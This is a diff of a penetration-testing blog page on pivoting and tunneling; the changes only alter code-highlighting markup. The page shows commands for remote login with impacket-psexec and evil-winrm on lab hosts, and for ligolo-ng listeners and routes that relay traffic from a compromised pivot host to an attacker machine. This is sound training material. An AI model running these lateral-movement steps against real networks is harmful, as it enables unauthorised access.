 <p class='item-img' data-src='https://github.com/user-attachments/assets/a9a7cd7d-fdd1-4cac-82d3-823e25396632'><img src="https://github.com/user-attachments/assets/a9a7cd7d-fdd1-4cac-82d3-823e25396632" alt="image"></p>
 <ul>
 <li>Use <code>start</code> to create a tunnel on ligolo-ng, always start proxy with root-:</li>
@@ -778,20 +778,20 @@ document.addEventListener("pjax:complete", reset);reset()})</script><meta name="
 <p>Login with impacket, install impacket with-:</p>
 </li>
 </ul>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">git <span class="built_in">clone</span> https://github.com/SecureAuthCorp/impacket.git impacket</span><br><span class="line"><span class="built_in">cd</span> impacket</span><br><span class="line"><span class="built_in">sudo</span> apt install python3-impacket</span><br><span class="line"><span class="built_in">sudo</span> python3 ./setup.py install</span><br></pre></td></tr></table></figure>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><code class="hljs bash">git <span class="hljs-built_in">clone</span> https://github.com/SecureAuthCorp/impacket.git impacket<br><span class="hljs-built_in">cd</span> impacket<br><span class="hljs-built_in">sudo</span> apt install python3-impacket<br><span class="hljs-built_in">sudo</span> python3 ./setup.py install<br></code></pre></td></tr></table></figure>
 <ul>
 <li>Creating binary for any impacket script-:</li>
 </ul>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">sudo cp /usr/bin/impacket-secretsdump /usr/bin/impacket-psexec</span><br><span class="line">sudo chmod +x /usr/bin/impacket-psexec</span><br><span class="line">sudo chown user:user /usr/bin/impacket-psexec</span><br></pre></td></tr></table></figure>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><code class="hljs plaintext">sudo cp /usr/bin/impacket-secretsdump /usr/bin/impacket-psexec<br>sudo chmod +x /usr/bin/impacket-psexec<br>sudo chown user:user /usr/bin/impacket-psexec<br></code></pre></td></tr></table></figure>
 <ul>
 <li>Using impacket-exec-:</li>
 </ul>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">impacket-psexec [user]:[password]@172.16.5.19</span><br></pre></td></tr></table></figure>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash">impacket-psexec [user]:[password]@172.16.5.19<br></code></pre></td></tr></table></figure>
 <p class='item-img' data-src='https://github.com/user-attachments/assets/b7b9230c-a1c6-4b96-aae7-e353d038ec90'><img src="https://github.com/user-attachments/assets/b7b9230c-a1c6-4b96-aae7-e353d038ec90" alt="image"></p>
 <ul>
 <li>Or use evil-winrm-:</li>
 </ul>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">evil-winrm <span class="attr">-i</span> [ip] <span class="attr">-u</span> [user] <span class="attr">-p</span> [password]</span><br></pre></td></tr></table></figure>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash">evil-winrm <span class="hljs-attr">-i</span> [ip] <span class="hljs-attr">-u</span> [user] <span class="hljs-attr">-p</span> [password]<br></code></pre></td></tr></table></figure>
 <p class='item-img' data-src='https://github.com/user-attachments/assets/d0f505ae-bde6-478f-8376-4370696576a8'><img src="https://github.com/user-attachments/assets/d0f505ae-bde6-478f-8376-4370696576a8" alt="image"></p>
 <ul>
 <li>Uploading with evil-winrm</li>
@@ -800,7 +800,7 @@ document.addEventListener("pjax:complete", reset);reset()})</script><meta name="
 <ul>
 <li>Knowing that the windows host cannot communicate directly with us, we’re going to setup a listener on the linux pivot using the listener_add command. This listener will redirect the traffic received by the linux host to our attacker machine.</li>
 </ul>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">listener_add --addr [pivot-host which is the host that got compromised at first]:8001 --to 0.0.0.0:8001</span><br></pre></td></tr></table></figure>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs ligolo-ng">listener_add --addr [pivot-host which is the host that got compromised at first]:8001 --to 0.0.0.0:8001<br></code></pre></td></tr></table></figure>
 <p class='item-img' data-src='https://github.com/user-attachments/assets/367a6b24-95fb-4713-b880-ad4664b361cb'><img src="https://github.com/user-attachments/assets/367a6b24-95fb-4713-b880-ad4664b361cb" alt="image"></p>
 <ul>
 <li>File transfer on host <code>5.19</code></li>
@@ -825,12 +825,12 @@ document.addEventListener("pjax:complete", reset);reset()})</script><meta name="
 <ul>
 <li>Create a new interface and start a tunnel-:</li>
 </ul>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">ifcreate --name ligolo1</span><br><span class="line">tunnel_start --tun ligolo1</span><br><span class="line">route_add --name ligolo1 --route 172.16.6.0/24</span><br></pre></td></tr></table></figure>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><code class="hljs ligolo-ng">ifcreate --name ligolo1<br>tunnel_start --tun ligolo1<br>route_add --name ligolo1 --route 172.16.6.0/24<br></code></pre></td></tr></table></figure>
 <p class='item-img' data-src='https://github.com/user-attachments/assets/52743ba0-5136-484f-ab1e-dae98d81ea4c'><img src="https://github.com/user-attachments/assets/52743ba0-5136-484f-ab1e-dae98d81ea4c" alt="image"></p>
 <ul>
 <li>Removing a route-:</li>
 </ul>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">sudo</span> ip route del 172.16.0.0/16 dev ligolo</span><br></pre></td></tr></table></figure>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash"><span class="hljs-built_in">sudo</span> ip route del 172.16.0.0/16 dev ligolo<br></code></pre></td></tr></table></figure>
 <ul>
 <li>Host on <code>172.16.6.155</code> with rdp-:</li>
 </ul>
@@ -841,6 +841,6 @@ document.addEventListener("pjax:complete", reset);reset()})</script><meta name="
 <ul>
 <li>Run with-:</li>
 </ul>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">ligolo-ng <span class="attr">-selfcert</span> config ligolo-ng.yaml</span><br></pre></td></tr></table></figure class='item-img' data-src='https://github.com/user-attachments/assets/fba98849-4c37-428e-9f8c-5d6bf98d7c5c'><img width="1144" height="377" alt="image" src="https://github.com/user-attachments/assets/fba98849-4c37-428e-9f8c-5d6bf98d7c5c" />
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash">ligolo-ng <span class="hljs-attr">-selfcert</span> config ligolo-ng.yaml<br></code></pre></td></tr></table></figure class='item-img' data-src='https://github.com/user-attachments/assets/fba98849-4c37-428e-9f8c-5d6bf98d7c5c'><img width="1144" height="377" alt="image" src="https://github.com/user-attachments/assets/fba98849-4c37-428e-9f8c-5d6bf98d7c5c" />
 <hr>
 <div id="paginator"></div></div><div id="post-footer"><div id="pages"><div class="footer-link" style="width: 50%;text-align:right;border-right:1px #fe2 solid"><a href="/posts/Windows/AD_attacks.html">← Next AD attacks</a></div><div class="footer-link" style="width: 50%;right:1px;border-left:1px #fe2 solid"><a href="/posts/Windows/AD_CS_attacks.html">AD_CS ESC8 Prev →</a></div></div></div></div><div class="bottom-btn"><div><a class="i-top" id="to-top" onClick="scrolls.scrolltop();" title="To Top" style="opacity: 0; display: none;">∧ </a><a class="i-index" id="to-index" onClick="tocControl.change()" title="To Catalog"><span class="tocBtnIconBar"></span><span class="tocBtnIconBar"></span><span class="tocBtnIconBar"></span></a><a class="i-color" id="color-mode" onClick="colorMode.change()" title="Change Theme"></a><a onclick="BgmControl()"><svg id="bgm-control" viewBox="0 0 30 34" fill="currentColor" style="width: 24px; transition: transform .3s;margin-top: 4px"><path d="M25.998 23.422V11.29h3.999v12.132h-3.999zM19.497 6.234h4.001v22.243h-4.001V6.234zM12.998.867h4v32.978h-4V.867zm-6.5 5.367h4.001v22.243H6.498V6.234zm-6.5 5.056h4v12.132h-4V11.29z"></path></svg><audio id="bgm" src="/audio/bgm.mp3" loop crossorigin="anonymous"> </audio></a></div></div></article><aside><div id="about"><a href="/" id="logo"><img src="/images/avatar.jpg" alt="root💀senseicat:~#" style="margin:0;border-radius:8px;"></a><h1 id="Dr"><a href="/">SENSEIXENUS</a></h1><div id="description"><p>Offensive-security researcher & CTF player. Writeups, field notes and vulnerability research by Ayejuyo Andrew Olumide (SENSEIXENUS).</p></div><div id="social-links"><a class="social" target="_blank" rel="noopener" href="https://github.com/SENSEiXENUS"><i class="fab fa-github" alt="GitHub"></i></a><a class="social" target="_blank" rel="noopener" href="https://twitter.com/sense1xenus"><i class="fab fa-twitter" alt="X"></i></a><a class="social" href="/atom.xml"><i class="fa fa-rss" alt="RSS"></i></a></div></div><div id="aside-block"><div id="toc-div"><h1>Catalog</h1><ol class="toc"><li class="toc-item toc-level-3"><a class="toc-link" href="#pivoting-tunneling-and-port-forwarding"><span class="toc-number">1.</span> <span class="toc-text">Pivoting,Tunneling and Port Forwarding</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#networking-behind-pivoting"><span class="toc-number">2.</span> <span class="toc-text">Networking behind Pivoting</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#protocols-ports-services"><span class="toc-number">3.</span> <span class="toc-text">Protocols, ports &amp; services</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#dynamic-port-forwarding-with-ssh-and-socks-tunneling"><span class="toc-number">4.</span> <span class="toc-text">Dynamic Port Forwarding with SSH and SOCKS Tunneling</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#setting-up-for-pivot"><span class="toc-number">5.</span> <span class="toc-text">Setting up for pivot-:</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#dynamic-port-fowarding-with-ssh-and-proxychains"><span class="toc-number">6.</span> <span class="toc-text">Dynamic port fowarding with ssh and proxychains</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#using-proxychains-with-metasploit"><span class="toc-number">7.</span> <span class="toc-text">Using proxychains with Metasploit</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#remote-reverse-portforwarding-with-ssh"><span class="toc-number">8.</span> <span class="toc-text">Remote&#x2F;Reverse Portforwarding with SSH</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#meterprreter-tunnelling-and-port-forwarding"><span class="toc-number">9.</span> <span class="toc-text">Meterprreter tunnelling and port forwarding</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#ping-sweep-on-windows-host"><span class="toc-number">10.</span> <span class="toc-text">Ping sweep on Windows Host</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#port-forwarding-with-metasploit"><span class="toc-number">11.</span> <span class="toc-text">Port forwarding with metasploit</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#meterpreter-reverse-port-forwarding"><span class="toc-number">12.</span> <span class="toc-text">Meterpreter Reverse Port Forwarding</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#socat-redirection-with-a-reverse-shell"><span class="toc-number">13.</span> <span class="toc-text">Socat redirection with a reverse shell</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#socat-redirection-with-bind-shell"><span class="toc-number">14.</span> <span class="toc-text">Socat redirection with  bind shell</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#portforwarding-with-socat"><span class="toc-number">15.</span> <span class="toc-text">Portforwarding with socat</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#ssh-for-windows-plink-exe"><span class="toc-number">16.</span> <span class="toc-text">SSH for windows:- plink.exe</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#pivoting-with-sshuttle"><span class="toc-number">17.</span> <span class="toc-text">Pivoting with sshuttle</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#using-netsh-to-port-forward-on-windows"><span class="toc-number">18.</span> <span class="toc-text">Using Netsh to port forward on windows</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#portforwarding-with-dnscat"><span class="toc-number">19.</span> <span class="toc-text">Portforwarding with dnscat</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#chisel"><span class="toc-number">20.</span> <span class="toc-text">Chisel</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#chisel-reverse-pivot"><span class="toc-number">21.</span> <span class="toc-text">Chisel Reverse Pivot</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#double-pivoting-with-socksoverrdp"><span class="toc-number">22.</span> <span class="toc-text">Double Pivoting with SocksoverRDP</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#ligolo-ng"><span class="toc-number">23.</span> <span class="toc-text">Ligolo-ng</span></a></li></ol></div></div><footer><nobr>Published with <a target="_blank" rel="noopener" href="http://hexo.io">Hexo</a></nobr><wbr><nobr> Theme <a target="_blank" rel="noopener" href="https://github.com/Yue-plus/hexo-theme-arknights">Arknights</a></nobr><wbr><nobr> by <a target="_blank" rel="noopener" href="https://github.com/Yue-plus">Yue_plus</a></nobr></footer></aside></main><canvas id="canvas-dust"></canvas><script defer src="/js/slide.js"></script></body></html>
